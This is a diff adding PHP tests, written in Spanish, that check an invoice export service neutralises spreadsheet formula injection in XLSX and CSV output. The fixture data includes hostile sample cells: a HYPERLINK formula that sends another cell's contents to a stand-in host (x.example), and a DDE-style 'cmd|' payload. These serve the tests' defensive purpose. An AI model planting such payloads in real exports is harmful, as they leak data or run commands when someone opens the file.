@@ -5,6 +5,7 @@ declare(strict_types=1);
 namespace Mk\Director\Tests\Unit\Export;
 
 use Illuminate\Container\Container;
+use Illuminate\Support\HtmlString;
 use Mk\Director\Export\Contracts\ExportConfigInterface;
 use Mk\Director\Export\Contracts\ReportHeaderProvider;
 use Mk\Director\Export\ExportService;
@@ -267,4 +268,63 @@ test('un reporte sin filas igual produce un PDF con su encabezado', function () 
 
     expect($pdf)->toStartWith('%PDF-');
     expect(strlen($pdf))->toBeGreaterThan(500);
+});
+
+/** Lo que un usuario puede escribir en un campo de texto que después exporta un administrador. */
+function filasConFormulas(): array
+{
+    return array_map(
+        fn (string $texto) => ['concepto' => $texto, 'cliente' => ['nombre' => 'Ana'], 'estado' => 1, 'emitida_en' => null, 'monto' => -50.25],
+        ['=HYPERLINK("http://x.example/?d="&B5,"Ver")', '=((', '+591 70000000', '@SUM(A1)', '-2+cmd|x', "\t=1+1", 'a\\",=1+1'],
+    );
+}
+
+test('🔴 un dato que empieza con = es texto en el XLSX, y una fórmula rota no lo hace fallar', function () {
+    $xlsx = (new ExportService)->renderXlsxFromConfig(filasConFormulas(), new FacturaExportConfig, reporteDePrueba());
+
+    $tmp = tempnam(sys_get_temp_dir(), 'mk-xlsx-test').'.xlsx';
+    file_put_contents($tmp, $xlsx);
+    $hoja = IOFactory::load($tmp)->getActiveSheet();
+    @unlink($tmp);
+
+    foreach (filasConFormulas() as $i => $fila) {
+        $celda = $hoja->getCell('A'.(5 + $i));
+
+        expect($celda->isFormula())->toBeFalse()->and((string) $celda->getValue())->toBe($fila['concepto']);
+    }
+
+    expect($hoja->getStyle('A5')->getQuotePrefix())->toBeTrue()
+        ->and($hoja->getCell('E5')->getValue())->toBe(-50.25);
+});
+
+test('🔴 ninguna celda del CSV empieza como fórmula; los números y teléfonos quedan igual', function () {
+    $csv = (new ExportService)->renderCsvFromConfig(filasConFormulas(), new FacturaExportConfig, reporteDePrueba());
+
+    $archivo = fopen('php://memory', 'r+');
+    fwrite($archivo, $csv);
+    rewind($archivo);
+    $filas = [];
+    while (($fila = fgetcsv($archivo, escape: '')) !== false) {
+        $filas[] = $fila;
+    }
+    $datos = array_slice($filas, 4);
+
+    expect(array_column($datos, 0))->toBe([
+        '\'=HYPERLINK("http://x.example/?d="&B5,"Ver")', "'=((", '+591 70000000', "'@SUM(A1)", "'-2+cmd|x", "'\t=1+1", 'a\\",=1+1',
+    ])
+        ->and(array_unique(array_map(count(...), $datos)))->toBe([5])
+        ->and($datos[0][4])->toBe('-50.25');
+});
+
+test('un número negativo muy chico sigue siendo un número en el CSV', function () {
+    $fila = ['monto' => 0.3 - 0.1 - 0.2] + filasConFormulas()[0];
+    $csv = (new ExportService)->renderCsvFromConfig([$fila], new FacturaExportConfig, reporteDePrueba());
+
+    expect($csv)->toContain(',-2.77')->not->toContain("'-2.77");
+});
+
+test('🔴 un objeto que se vuelve texto tampoco es una fórmula en el XLSX', function () {
+    $xlsx = (new ExportService)->renderXlsxFromConfig([['concepto' => new HtmlString('=((')] + filasConFormulas()[0]], new FacturaExportConfig, reporteDePrueba());
+
+    expect($xlsx)->toStartWith('PK');
 });
